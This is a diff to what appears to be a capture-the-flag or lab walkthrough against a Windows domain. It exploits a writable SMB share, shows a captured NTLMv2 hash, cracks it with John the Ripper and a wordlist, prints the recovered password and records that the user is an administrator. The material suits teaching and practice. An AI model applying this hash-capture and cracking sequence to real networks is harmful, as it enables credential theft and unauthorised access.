@@ -168,8 +168,41 @@ SMB         10.1.78.105     445    INTRANET         MDRepo          READ,WRITE
 
 #### Exploit the writable
 
+![](assets/Pasted%20image%2020270101201308.png)
 
+```
+[SMB] NTLMv2-SSP Client   : 10.1.78.105
+[SMB] NTLMv2-SSP Username : LUMONS\harmonyc
+[SMB] NTLMv2-SSP Hash     : harmonyc::LUMONS:ed18c84bb78f4837:0842F6BFF6F9468DE6E129DBC4F529B5:010100000000000000755AB92A9ADD011FA7A698726A1BCA0000000002000800460055005700500001001E00570049004E002D00460056004B0035003900310056005A0057004A00450004003400570049004E002D00460056004B0035003900310056005A0057004A0045002E0046005500570050002E004C004F00430041004C000300140046005500570050002E004C004F00430041004C000500140046005500570050002E004C004F00430041004C000700080000755AB92A9ADD0106000400020000000800300030000000000000000000000000300000A9892E50003492EF609F6AC63EE32AED808A80B687324A73628BBBFC738E2CC60A001000000000000000000000000000000000000900260063006900660073002F00310030002E003200300030002E003100350032002E003100330036000000000000000000                                             
+```
 
+%%
+DOMAIN=lumons.hacksmarter
+IP=10.1.78.105
+USER=harmonyc
+PASS='h@rmony08'
+%%
+
+#### Crack
+
+```
+john hash_ntlm --wordlist=/usr/share/wordlists/rockyou.txt 
+Using default input encoding: UTF-8
+Loaded 1 password hash (netntlmv2, NTLMv2 C/R [MD4 HMAC-MD5 32/64])
+Will run 5 OpenMP threads
+Press 'q' or Ctrl-C to abort, almost any other key for status
+h@rmony08        (harmonyc)     
+1g 0:00:00:02 DONE (2027-01-01 20:13) 0.4807g/s 3780Kp/s 3780Kc/s 3780KC/s hand224fact058..giugno81
+Use the "--show --format=netntlmv2" options to display all of the cracked passwords reliably
+Session completed. 
+
+```
+
+#### From bloodhound, it tells harmonyc is one of the administrator member, So I used it to login the intranet system and found something different.
+
+![](assets/Pasted%20image%2020270101201935.png)
+
+![](assets/Pasted%20image%2020270101201747.png)
 ## Post Exploitation 
 ## Privilege Escalation 
 
